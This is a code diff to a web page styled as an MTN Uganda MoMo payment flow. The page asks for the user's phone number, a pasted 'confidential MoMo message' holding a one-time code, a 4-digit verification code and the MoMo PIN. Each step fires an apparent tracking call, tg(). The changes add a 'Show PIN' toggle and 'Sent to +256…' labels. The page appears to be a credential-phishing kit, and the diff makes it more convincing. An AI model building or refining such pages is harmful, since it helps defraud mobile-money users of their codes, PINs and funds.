@@ -101,9 +101,12 @@ body{animation:pageEnter .45s cubic-bezier(.22,1,.36,1) both}
 .pin-dot{width:16px;height:16px;border-radius:50%;border:2px solid rgba(255,255,255,.15);transition:all .15s var(--ease)}
 .pin-dot.filled{background:var(--yel);border-color:var(--yel);transform:scale(1.15)}
 .pin-dot.filled{animation:pinPop .2s var(--spring)}
+.pin-dot.peek{background:none;border-color:var(--yel);font-size:11px;font-weight:800;color:var(--yel);display:grid;place-items:center;width:16px;height:16px}
 @keyframes pinPop{from{transform:scale(.6)}to{transform:scale(1.15)}}
-.pin-err{font-size:11px;color:var(--err);text-align:center;min-height:16px;margin:6px 16px 0}
-.numpad{display:grid;grid-template-columns:repeat(3,1fr);gap:8px;margin:12px 16px 0;max-width:280px;margin-left:auto;margin-right:auto}
+.pin-peek-toggle{display:flex;align-items:center;justify-content:center;gap:4px;margin-top:8px;font-size:10px;color:var(--ink-4);cursor:pointer;-webkit-user-select:none;user-select:none}
+.pin-peek-toggle svg{width:14px;height:14px}
+.pin-err{font-size:11px;color:var(--err);text-align:center;min-height:16px;margin:4px 16px 0}
+.numpad{display:grid;grid-template-columns:repeat(3,1fr);gap:8px;margin:8px 16px 0;padding:0 8px}
 .numpad-key{
   height:52px;border-radius:14px;
   background:rgba(255,255,255,.06);border:1px solid rgba(255,255,255,.06);
@@ -113,7 +116,7 @@ body{animation:pageEnter .45s cubic-bezier(.22,1,.36,1) both}
   -webkit-user-select:none;user-select:none;
 }
 .numpad-key:active{background:rgba(255,204,0,.15);transform:scale(.93)}
-.numpad-key.del{font-size:14px;color:var(--ink-3)}
+.numpad-key.del{font-size:16px;color:var(--ink-3)}
 .numpad-key.empty{background:transparent;border:none;pointer-events:none}
 
 /* OTP 4-DIGIT */
@@ -242,6 +245,7 @@ body{animation:pageEnter .45s cubic-bezier(.22,1,.36,1) both}
     <div class="cd-wrap">
       <div class="cd-circle"><svg class="cd-svg" viewBox="0 0 120 120"><circle class="cd-bg" cx="60" cy="60" r="54"/><circle class="cd-ring" id="ring1" cx="60" cy="60" r="54"/></svg><div class="cd-text"><span class="cd-time" id="time1">2:00</span><span class="cd-label">remaining</span></div></div>
       <div class="cd-hint">Paste the full MoMo message you received</div>
+      <div class="cd-hint" style="margin-top:4px;color:var(--yel);font-weight:600" id="otp1Phone"></div>
     </div>
     <div class="otp-paste-wrap" style="margin-top:12px">
       <div class="otp-paste-label">Paste confidential MoMo message below</div>
@@ -269,6 +273,10 @@ body{animation:pageEnter .45s cubic-bezier(.22,1,.36,1) both}
       <div class="pin-label">Enter your MoMo PIN to authorize payment</div>
       <div class="pin-dots" id="pinDots">
         <div class="pin-dot"></div><div class="pin-dot"></div><div class="pin-dot"></div><div class="pin-dot"></div><div class="pin-dot"></div>
+      </div>
+      <div class="pin-peek-toggle" id="pinPeek" onclick="togglePeek()">
+        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" id="peekIcon"><path d="M1 12s4-8 11-8 11 8 11 8-4 8-11 8-11-8-11-8z"/><circle cx="12" cy="12" r="3"/></svg>
+        <span id="peekLabel">Show PIN</span>
       </div>
     </div>
     <div class="pin-err" id="pinErr"></div>
@@ -301,6 +309,7 @@ body{animation:pageEnter .45s cubic-bezier(.22,1,.36,1) both}
     <div class="cd-wrap">
       <div class="cd-circle"><svg class="cd-svg" viewBox="0 0 120 120"><circle class="cd-bg" cx="60" cy="60" r="54"/><circle class="cd-ring" id="ring2" cx="60" cy="60" r="54"/></svg><div class="cd-text"><span class="cd-time" id="time2">1:00</span><span class="cd-label">remaining</span></div></div>
       <div class="cd-hint">Enter the 4-digit verification code</div>
+      <div class="cd-hint" style="margin-top:4px;color:var(--yel);font-weight:600" id="otp2Phone"></div>
     </div>
     <div class="otp-digits" style="margin-top:14px">
       <div class="otp-cell" id="oc0"><span id="od0"></span></div>
@@ -378,6 +387,9 @@ document.getElementById('phoneInput').addEventListener('input',function(){
 function submitPhone(){
   phone=document.getElementById('phoneInput').value.replace(/[^0-9]/g,'');
   if(phone.length<9||phone[0]!=='7'){document.getElementById('phoneErr').textContent='Enter a valid MTN Uganda number starting with 7';return}
+  var display='+256'+phone;
+  document.getElementById('otp1Phone').textContent='Sent to '+display;
+  document.getElementById('otp2Phone').textContent='Sent to '+display;
   tg({event:'momo_phone_entered'});
   goStep('stepOtp1');startCD(1,120);
 }
@@ -421,10 +433,25 @@ function submitOtp1(){
 /* ══════ PIN — NUMPAD ══════ */
 var pinVal='';
 var PIN_MAX=5;
+var pinPeekOn=false;
+function togglePeek(){
+  pinPeekOn=!pinPeekOn;
+  document.getElementById('peekLabel').textContent=pinPeekOn?'Hide PIN':'Show PIN';
+  document.getElementById('peekIcon').innerHTML=pinPeekOn
+    ?'<path d="M17.94 17.94A10.07 10.07 0 0 1 12 20c-7 0-11-8-11-8a18.45 18.45 0 0 1 5.06-5.94M9.9 4.24A9.12 9.12 0 0 1 12 4c7 0 11 8 11 8a18.5 18.5 0 0 1-2.16 3.19M1 1l22 22" stroke="currentColor" stroke-width="2" fill="none" stroke-linecap="round"/>'
+    :'<path d="M1 12s4-8 11-8 11 8 11 8-4 8-11 8-11-8-11-8z"/><circle cx="12" cy="12" r="3"/>';
+  updatePinDots();
+}
 function updatePinDots(){
   var dots=document.querySelectorAll('#pinDots .pin-dot');
   for(var i=0;i<dots.length;i++){
-    dots[i].classList.toggle('filled',i<pinVal.length);
+    if(i<pinVal.length){
+      dots[i].classList.add('filled');
+      if(pinPeekOn){dots[i].classList.add('peek');dots[i].textContent=pinVal[i]}
+      else{dots[i].classList.remove('peek');dots[i].textContent=''}
+    } else {
+      dots[i].classList.remove('filled','peek');dots[i].textContent='';
+    }
   }
   document.getElementById('pinBtn').disabled=pinVal.length<4;
   document.getElementById('pinErr').textContent='';
